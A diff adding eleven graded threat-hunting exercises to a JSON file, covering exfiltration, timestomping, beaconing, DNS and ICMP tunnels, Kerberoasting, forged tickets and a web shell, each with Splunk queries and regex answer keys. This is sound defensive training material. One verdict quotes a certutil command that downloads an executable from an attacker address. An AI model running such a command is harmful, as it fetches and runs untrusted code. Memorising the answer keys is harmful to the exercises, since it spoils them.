@@ -797,5 +797,607 @@
   },
   "verdict": "Confirmed. On WS-FIN-04 (l.hassan) at day 2 10:06 cmd ran certutil -urlcache -split -f http://203.0.113.94/t.txt C:\\Users\\Public\\t.exe (212 KB, user agent 'CertUtil URL Agent'); t.exe ran a minute later and the local account support$ was created at 10:10. y.salem's certutil -hashfile on WS-IT-02 is a normal checksum. Isolate WS-FIN-04, delete support$, block 203.0.113.94, and add a rule for certutil with urlcache.",
   "ar": "certutil نزّل ملف من 203.0.113.94 على WS-FIN-04، اشتغل، واتعمل حساب support$. استخدام -hashfile على WS-IT-02 طبيعي."
+ },
+ {
+  "id": "H14",
+  "title": "The tool is gone. The disk remembers it",
+  "att": [
+   "T1070.004",
+   "T1567.002"
+  ],
+  "tier": 2,
+  "hyp": "If somebody copied data out and then deleted the tool, Prefetch still shows that it ran, SRUM shows how much it sent, and the USN journal shows how it was deleted.",
+  "intel": "Data-theft crews copy with a cloud sync tool and then wipe the tool with a secure-delete program before the ransom note comes.",
+  "data": [
+   "Prefetch",
+   "SRUM",
+   "UsnJournal"
+  ],
+  "steps": [
+   "Which programs ran from folders where no software lives?",
+   "Which application sent gigabytes on that PC?",
+   "What happened to the file in the USN journal, and in which order?",
+   "Is the biggest sender in the company always the thief? Check the second one too."
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Host",
+    "accept": [
+     "WS-SAL-03"
+    ]
+   },
+   {
+    "k": "tool",
+    "label": "Program that sent the data",
+    "accept": [
+     "rclone(\\.exe)?"
+    ]
+   },
+   {
+    "k": "gb",
+    "label": "Sent, in GB (one digit after the point)",
+    "accept": [
+     "6[.,]8\\d*"
+    ]
+   },
+   {
+    "k": "wipe",
+    "label": "Program used to wipe it",
+    "accept": [
+     "sdelete(64)?(\\.exe)?"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=disk sourcetype=\"disk:prefetch\" NOT Path=\"*Program Files*\" NOT Path=\"*Windows*\" | table TimeGenerated Computer Executable Path",
+   "tool": "index=disk sourcetype=\"disk:srum\" | sort - BytesSent | head 5 | table Computer User App BytesSent",
+   "gb": "index=disk sourcetype=\"disk:srum\" App=rclone.exe | eval GB=round(BytesSent/1000000000,1) | table Computer GB",
+   "wipe": "index=disk Computer=WS-SAL-03 (sourcetype=\"disk:usnjrnl\" Folder=\"*PerfLogs*\") OR (sourcetype=\"disk:prefetch\" Path=\"*PerfLogs*\") | sort _time | table TimeGenerated sourcetype FileName Reason Executable"
+  },
+  "verdict": "Confirmed. rclone.exe ran twice from C:\\PerfLogs on WS-SAL-03, sent 6.84 GB under the user s.hegazy, and was overwritten, renamed and deleted by sdelete64.exe at 23:05. WS-MKT-05 also sent 2.1 GB, but with Creative Cloud from its normal folder. Contain: isolate the PC, block the cloud target, find out which files were read.",
+  "ar": "البرنامج اتمسح بس Prefetch وSRUM وUSN journal فضحوه: rclone بعت 6.84 جيجا وبعدين sdelete مسحه."
+ },
+ {
+  "id": "H15",
+  "title": "A file from 2019 that was born last night",
+  "att": [
+   "T1070.006"
+  ],
+  "tier": 3,
+  "hyp": "If an attacker changed the date of a file to hide it, the two timestamps in the MFT do not agree: $STANDARD_INFORMATION can be changed by a program, $FILE_NAME is written by the system.",
+  "intel": "Loaders often copy the date of a neighbour file so that a sort by date shows nothing new.",
+  "data": [
+   "MFT"
+  ],
+  "steps": [
+   "List files where SI_Created and FN_Created are different.",
+   "In which folder is the file, and which names stand next to it?",
+   "When did it really arrive?"
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Host",
+    "accept": [
+     "WS-ENG-05"
+    ]
+   },
+   {
+    "k": "file",
+    "label": "File",
+    "accept": [
+     "wbemsvcs(\\.dll)?"
+    ]
+   },
+   {
+    "k": "real",
+    "label": "Real creation time (hh:mm, 10 March)",
+    "accept": [
+     "0?1:12"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=disk sourcetype=\"disk:mft\" | where SI_Created != FN_Created | table Computer FullPath SI_Created FN_Created",
+   "file": "index=disk sourcetype=\"disk:mft\" Computer=WS-ENG-05 FullPath=\"*System32*\" | table FullPath SI_Created FN_Created",
+   "real": "index=disk sourcetype=\"disk:mft\" FullPath=\"*wbemsvcs.dll\" | table FN_Created"
+  },
+  "verdict": "Confirmed. wbemsvcs.dll in System32 says 2019-12-07 like the real wbem files next to it, but $FILE_NAME says 10 March 2027, 01:12. The name imitates a Windows library. Collect the file, find the process that wrote it (Sysmon 11) and hunt for its hash.",
+  "ar": "التاريخ المعروض 2019 والتاريخ الحقيقي امبارح بالليل — timestomping."
+ },
+ {
+  "id": "H16",
+  "title": "One hash, two PCs, no publisher",
+  "att": [
+   "T1036.005",
+   "T1204.002"
+  ],
+  "tier": 1,
+  "hyp": "If a new program is on only a few of our PCs, has no publisher and lives in a user profile, it is worth a look.",
+  "intel": "Stacking: count every hash over all PCs and read the list from the bottom.",
+  "data": [
+   "Amcache"
+  ],
+  "steps": [
+   "Count the PCs for each SHA1.",
+   "Sort from the rarest.",
+   "Which rare one has no publisher?",
+   "Which rare one is a normal admin tool?"
+  ],
+  "q": [
+   {
+    "k": "file",
+    "label": "File name",
+    "accept": [
+     "OneDriveUpdater(\\.exe)?"
+    ]
+   },
+   {
+    "k": "n",
+    "label": "Number of PCs",
+    "accept": [
+     "2|two"
+    ]
+   },
+   {
+    "k": "first",
+    "label": "First PC",
+    "accept": [
+     "WS-HR-03"
+    ]
+   },
+   {
+    "k": "benign",
+    "label": "Rare but harmless program",
+    "accept": [
+     "putty(\\.exe)?"
+    ]
+   }
+  ],
+  "proof": {
+   "file": "index=disk sourcetype=\"disk:amcache\" | stats dc(Computer) as pcs values(FullPath) as path by SHA1 FileName Publisher | sort pcs | head 5",
+   "n": "index=disk sourcetype=\"disk:amcache\" FileName=OneDriveUpdater.exe | stats dc(Computer) as pcs",
+   "first": "index=disk sourcetype=\"disk:amcache\" FileName=OneDriveUpdater.exe | sort _time | table TimeGenerated Computer FullPath",
+   "benign": "index=disk sourcetype=\"disk:amcache\" FullPath=\"C:\\\\Tools*\" | table Computer FileName Publisher"
+  },
+  "verdict": "Confirmed. OneDriveUpdater.exe is in the Roaming folder of two users and has no publisher; the real OneDrive is signed and lives in Program Files. putty.exe is rare too, but has a publisher and an owner in engineering. Rare is a reason to look, not a verdict.",
+  "ar": "عدّ كل هاش على كام جهاز: ملف واحد على جهازين من غير ناشر — ده المشبوه."
+ },
+ {
+  "id": "H17",
+  "title": "It starts by itself, but not from the Run key",
+  "att": [
+   "T1546.008",
+   "T1546.015"
+  ],
+  "tier": 2,
+  "hyp": "If an attacker wants to survive a restart, he does not have to use the Run key. Image hijacks and COM objects start programs as well, and nobody looks there.",
+  "intel": "A debugger on sethc.exe opens a command window on the logon screen after five times Shift.",
+  "data": [
+   "Autoruns"
+  ],
+  "steps": [
+   "Look at every category except Logon.",
+   "Which entry gives a command window before anybody has logged on?",
+   "Which entry loads a library from a user profile?",
+   "One Run entry is not signed. Is it an attack?"
+  ],
+  "q": [
+   {
+    "k": "acc",
+    "label": "Host with the back door on the logon screen",
+    "accept": [
+     "WS-OPS-03"
+    ]
+   },
+   {
+    "k": "com",
+    "label": "Host with the COM hijack",
+    "accept": [
+     "WS-LEG-02"
+    ]
+   },
+   {
+    "k": "dll",
+    "label": "Library that it loads",
+    "accept": [
+     "mscache(\\.dll)?"
+    ]
+   }
+  ],
+  "proof": {
+   "acc": "index=disk sourcetype=\"disk:autoruns\" NOT Category=Logon | table Computer Category Location ImagePath Signer",
+   "com": "index=disk sourcetype=\"disk:autoruns\" Category=\"COM Hijack\" | table Computer ImagePath",
+   "dll": "index=disk sourcetype=\"disk:autoruns\" Signer=\"not verified\" | table Computer Entry ImagePath"
+  },
+  "verdict": "Confirmed twice. WS-OPS-03: sethc.exe has cmd.exe as debugger; the file is signed by Microsoft, so a filter for unsigned files misses it. WS-LEG-02: a COM class of the user points to mscache.dll in AppData. KeePassHelper on WS-ENG-01 is unsigned but is a known tool of engineering.",
+  "ar": "persistence من غير Run key: sticky keys على جهاز وCOM hijack على جهاز تاني."
+ },
+ {
+  "id": "H18",
+  "title": "A heartbeat that tries not to look like one",
+  "att": [
+   "T1071.001",
+   "T1573"
+  ],
+  "tier": 2,
+  "hyp": "If malware calls home, the pauses are nearly equal, the sizes are nearly equal, and the number of calls is too high for a person.",
+  "intel": "Jitter of 20% makes the pauses unequal, but the average and the sizes stay.",
+  "data": [
+   "ZeekConn",
+   "ZeekSsl"
+  ],
+  "steps": [
+   "Count connections for each pair of source and destination.",
+   "For the biggest pairs compare the smallest and the largest orig_bytes.",
+   "Which certificate does the server show?",
+   "One other pair is just as regular. Why is it harmless?"
+  ],
+  "q": [
+   {
+    "k": "src",
+    "label": "Source address",
+    "accept": [
+     "10\\.10\\.4\\.14"
+    ]
+   },
+   {
+    "k": "dst",
+    "label": "Destination",
+    "accept": [
+     "203\\.0\\.113\\.61"
+    ]
+   },
+   {
+    "k": "iss",
+    "label": "Issuer of the certificate",
+    "accept": [
+     "(CN=)?localhost"
+    ]
+   },
+   {
+    "k": "ok",
+    "label": "Host with the harmless heartbeat",
+    "accept": [
+     "SRV-MON-01|10\\.10\\.1\\.59"
+    ]
+   }
+  ],
+  "proof": {
+   "src": "index=zeek sourcetype=\"zeek:conn\" proto=tcp | stats count min(orig_bytes) as lo max(orig_bytes) as hi avg(duration) as dur by src_ip dest_ip | where count > 100 | sort - count",
+   "dst": "index=zeek sourcetype=\"zeek:conn\" src_ip=10.10.4.14 | stats count by dest_ip | sort - count",
+   "iss": "index=zeek sourcetype=\"zeek:ssl\" validation=\"self signed certificate\" | stats count by src_ip dest_ip issuer ja3",
+   "ok": "index=zeek sourcetype=\"zeek:conn\" src_ip=10.10.1.59 proto=tcp | stats count by src_ip dest_ip"
+  },
+  "verdict": "Confirmed. WS-HR-04 (10.10.4.14) calls 203.0.113.61 about every 15 minutes, day and night, always 512 to 530 bytes, with a self-signed certificate 'CN=localhost' and no server name. SRV-MON-01 is just as regular, but it is a monitoring server that talks to a known vendor with a valid certificate.",
+  "ar": "نبضة كل 15 دقيقة تقريبًا بنفس الحجم وشهادة self-signed — C2."
+ },
+ {
+  "id": "H19",
+  "title": "One phone call of ten hours",
+  "att": [
+   "T1572",
+   "T1219"
+  ],
+  "tier": 2,
+  "hyp": "If somebody keeps a tunnel open, we see one connection with a very long duration instead of many short ones.",
+  "intel": "Beacon hunts miss a tunnel, because it is only one line in the log.",
+  "data": [
+   "ZeekConn"
+  ],
+  "steps": [
+   "Sort by duration.",
+   "Which long connections leave the company?",
+   "Does Zeek know the protocol on port 443?"
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Server",
+    "accept": [
+     "SRV-FILE-04|10\\.10\\.1\\.57"
+    ]
+   },
+   {
+    "k": "dst",
+    "label": "Destination",
+    "accept": [
+     "203\\.0\\.113\\.88"
+    ]
+   },
+   {
+    "k": "h",
+    "label": "Duration in hours (rounded)",
+    "accept": [
+     "10"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=zeek sourcetype=\"zeek:conn\" | sort - duration | head 5 | table TimeGenerated src_ip dest_ip dest_port service duration orig_bytes",
+   "dst": "index=zeek sourcetype=\"zeek:conn\" duration>3600 NOT dest_ip=\"10.*\" | table src_ip dest_ip service",
+   "h": "index=zeek sourcetype=\"zeek:conn\" dest_ip=203.0.113.88 | eval hours=round(duration/3600,0) | table hours"
+  },
+  "verdict": "Confirmed. The file server SRV-FILE-04 kept one connection to 203.0.113.88:443 open for 10.4 hours. Zeek could not see TLS on it (service '-'), so it is something else on port 443. The second long line is an engineer's SSH session to the internal jump host.",
+  "ar": "اتصال واحد مفتوح 10 ساعات من file server على 443 وهو مش TLS — نفق."
+ },
+ {
+  "id": "H20",
+  "title": "Names that are too long to be names",
+  "att": [
+   "T1071.004",
+   "T1048"
+  ],
+  "tier": 2,
+  "hyp": "If data leaves inside DNS, the names are long and random, there are many different ones under one domain, and TXT is asked often.",
+  "intel": "Some security products also use strange-looking names for lookups.",
+  "data": [
+   "ZeekDns"
+  ],
+  "steps": [
+   "Group by the parent domain and count different names.",
+   "Compare the length and the type.",
+   "Which domain is a security product?"
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Source host or address",
+    "accept": [
+     "WS-OPS-02|10\\.10\\.8\\.12"
+    ]
+   },
+   {
+    "k": "dom",
+    "label": "Domain",
+    "accept": [
+     "(s\\.)?metrics-cdn\\.example"
+    ]
+   },
+   {
+    "k": "type",
+    "label": "Query type",
+    "accept": [
+     "TXT"
+    ]
+   },
+   {
+    "k": "ok",
+    "label": "Harmless domain with many different names",
+    "accept": [
+     "av-lookup\\.example"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=zeek sourcetype=\"zeek:dns\" qtype=TXT | stats count dc(query) as names avg(query_length) as len by src_ip",
+   "dom": "index=zeek sourcetype=\"zeek:dns\" query_length>50 | head 5 | table src_ip query qtype",
+   "type": "index=zeek sourcetype=\"zeek:dns\" | stats count by qtype",
+   "ok": "index=zeek sourcetype=\"zeek:dns\" query=\"*.av-lookup.example\" | head 5 | table src_ip query qtype query_length"
+  },
+  "verdict": "Confirmed. WS-OPS-02 asked 140 different TXT names of more than 60 characters under s.metrics-cdn.example in 26 minutes at 02:00. av-lookup.example also has many names, but they are short, type A, from the whole company and all day: an antivirus lookup.",
+  "ar": "140 اسم TXT طويل عشوائي تحت دومين واحد الساعة 2 بالليل — DNS tunnel."
+ },
+ {
+  "id": "H21",
+  "title": "A ping with luggage",
+  "att": [
+   "T1095",
+   "T1048.003"
+  ],
+  "tier": 1,
+  "hyp": "If data leaves in ICMP, the packets are much bigger and more frequent than a normal ping.",
+  "intel": "A normal Windows ping carries 32 bytes.",
+  "data": [
+   "ZeekConn"
+  ],
+  "steps": [
+   "Look only at ICMP.",
+   "Compare the bytes per line.",
+   "Who may ping all day?"
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Host or address",
+    "accept": [
+     "WS-LEG-01|10\\.10\\.9\\.11"
+    ]
+   },
+   {
+    "k": "dst",
+    "label": "Destination",
+    "accept": [
+     "203\\.0\\.113\\.144"
+    ]
+   },
+   {
+    "k": "mb",
+    "label": "Sent in total, in MB (rounded)",
+    "accept": [
+     "3|2[.,][56]\\d*"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=zeek sourcetype=\"zeek:conn\" proto=icmp | stats count sum(orig_bytes) as sent max(orig_bytes) as biggest by src_ip dest_ip | sort - sent",
+   "dst": "index=zeek sourcetype=\"zeek:conn\" proto=icmp orig_bytes>1000 | stats count by dest_ip",
+   "mb": "index=zeek sourcetype=\"zeek:conn\" proto=icmp dest_ip=203.0.113.144 | stats sum(orig_bytes) as b | eval MB=round(b/1000000,1) | table MB"
+  },
+  "verdict": "Confirmed. WS-LEG-01 sent 36 ICMP flows of 71,680 bytes each to 203.0.113.144 at 03:10, together 2.6 MB. The monitoring server pings all day with 224 bytes per line and stays inside. Block outgoing ICMP echo from clients.",
+  "ar": "ping حجمه 70 كيلو بدل 32 بايت — ICMP tunnel."
+ },
+ {
+  "id": "H22",
+  "title": "The patient Kerberoaster",
+  "att": [
+   "T1558.003"
+  ],
+  "tier": 2,
+  "hyp": "If somebody collects service tickets slowly and with AES, our RC4 rule is silent, but one user still touches many service accounts that he never used before.",
+  "intel": "New tools ask for AES tickets with minutes between them.",
+  "data": [
+   "DcSecurity"
+  ],
+  "steps": [
+   "Count different service accounts (names without $) for each user.",
+   "Look at the encryption type and at the pauses.",
+   "Who uses RC4, and is it an attack?"
+  ],
+  "q": [
+   {
+    "k": "user",
+    "label": "User",
+    "accept": [
+     "n\\.?ibrahim"
+    ]
+   },
+   {
+    "k": "n",
+    "label": "Number of service accounts",
+    "accept": [
+     "9|nine"
+    ]
+   },
+   {
+    "k": "gap",
+    "label": "Minutes between two requests",
+    "accept": [
+     "7"
+    ]
+   },
+   {
+    "k": "ok",
+    "label": "Account that uses RC4 for a known reason",
+    "accept": [
+     "svc_legacy"
+    ]
+   }
+  ],
+  "proof": {
+   "user": "index=dc EventID=4769 NOT ServiceName=\"*$\" | stats dc(ServiceName) as services by Account | sort - services",
+   "n": "index=dc EventID=4769 Account=n.ibrahim NOT ServiceName=\"*$\" | stats dc(ServiceName) as services",
+   "gap": "index=dc EventID=4769 Account=n.ibrahim NOT ServiceName=\"*$\" | sort _time | table TimeGenerated ServiceName TicketEncryptionType",
+   "ok": "index=dc TicketEncryptionType=0x17 | stats count by Account IpAddress"
+  },
+  "verdict": "Confirmed. n.ibrahim asked for 9 service accounts, one every 7 minutes, all with AES. No logon on those servers followed. svc_legacy uses RC4 from its own server every eight hours: old software. Reset the nine accounts and move them to gMSA.",
+  "ar": "Kerberoasting بطيء بـ AES: يوزر ماركتنج طلب 9 service accounts كل 7 دقايق."
+ },
+ {
+  "id": "H23",
+  "title": "Service tickets without a beginning",
+  "att": [
+   "T1558.001",
+   "T1550.003"
+  ],
+  "tier": 3,
+  "hyp": "If a ticket was forged or stolen, an account asks for service tickets (4769) from an address where it never asked for a TGT (4768).",
+  "intel": "A normal logon always has 4768 first.",
+  "data": [
+   "DcSecurity"
+  ],
+  "steps": [
+   "List account and address for 4768.",
+   "List account and address for 4769.",
+   "Which pair is only in the second list?",
+   "What was special about the encryption?"
+  ],
+  "q": [
+   {
+    "k": "acc",
+    "label": "Account",
+    "accept": [
+     "adm\\.?virt"
+    ]
+   },
+   {
+    "k": "ip",
+    "label": "Address",
+    "accept": [
+     "10\\.10\\.3\\.12|WS-MKT-02"
+    ]
+   },
+   {
+    "k": "enc",
+    "label": "Encryption type",
+    "accept": [
+     "0x17|rc4"
+    ]
+   },
+   {
+    "k": "n",
+    "label": "Number of services",
+    "accept": [
+     "4|four"
+    ]
+   }
+  ],
+  "proof": {
+   "acc": "index=dc (EventID=4768 OR EventID=4769) | eval tgt=if(EventID==4768,1,0) | stats sum(tgt) as tgts count by Account IpAddress | where tgts=0",
+   "ip": "index=dc Account=adm.virt | table TimeGenerated EventID IpAddress ServiceName",
+   "enc": "index=dc Account=adm.virt | stats count by TicketEncryptionType",
+   "n": "index=dc Account=adm.virt EventID=4769 | stats dc(ServiceName) as services"
+  },
+  "verdict": "Confirmed. adm.virt asked for four services from WS-MKT-02 at 02:40 without any 4768 in three days, and with RC4 while the domain uses AES. The PC is the one from the Kerberoasting hunt: the same intruder is now an administrator with a forged or stolen ticket. Treat it as a domain compromise.",
+  "ar": "تذاكر خدمة من غير TGT قبلها — تذكرة مزورة أو مسروقة من نفس جهاز الـ Kerberoasting."
+ },
+ {
+  "id": "H24",
+  "title": "A picture that ends with .aspx",
+  "att": [
+   "T1190",
+   "T1505.003"
+  ],
+  "tier": 1,
+  "hyp": "If a web shell was uploaded, one page is used by only one visitor, with POST, and it did not exist before.",
+  "intel": "Attackers choose names that look like pictures or styles.",
+  "data": [
+   "IIS"
+  ],
+  "steps": [
+   "Count visitors for each page.",
+   "Which page has one visitor and only POST?",
+   "What did this visitor do before?",
+   "Another address made many 404 errors. Who is it?"
+  ],
+  "q": [
+   {
+    "k": "page",
+    "label": "Page",
+    "accept": [
+     "(/orders/files/)?logo_small\\.aspx"
+    ]
+   },
+   {
+    "k": "ip",
+    "label": "Attacker",
+    "accept": [
+     "203\\.0\\.113\\.99"
+    ]
+   },
+   {
+    "k": "up",
+    "label": "Page used for the upload",
+    "accept": [
+     "(/orders/)?upload\\.aspx"
+    ]
+   },
+   {
+    "k": "n",
+    "label": "Commands sent to the shell",
+    "accept": [
+     "23"
+    ]
+   }
+  ],
+  "proof": {
+   "page": "index=iis status=200 method=POST | stats count dc(c_ip) as visitors by uri | sort visitors",
+   "ip": "index=iis uri=\"*logo_small.aspx\" | stats count by c_ip useragent",
+   "up": "index=iis c_ip=203.0.113.99 | sort _time | table TimeGenerated method uri status",
+   "n": "index=iis uri=\"*logo_small.aspx\" | stats count"
+  },
+  "verdict": "Confirmed. 203.0.113.99 tried upload.aspx six times (500, 500, 403, 500, then 200) and then sent 23 POST requests to /orders/files/logo_small.aspx, a page nobody else ever opened. The 90 errors at 11:00 are our own scanner SRV-DAST-01. Isolate the server, keep the file, look for child processes of w3wp.exe.",
+  "ar": "صفحة aspx محدش بيفتحها غير IP واحد وبـ POST بس — web shell."
  }
 ]
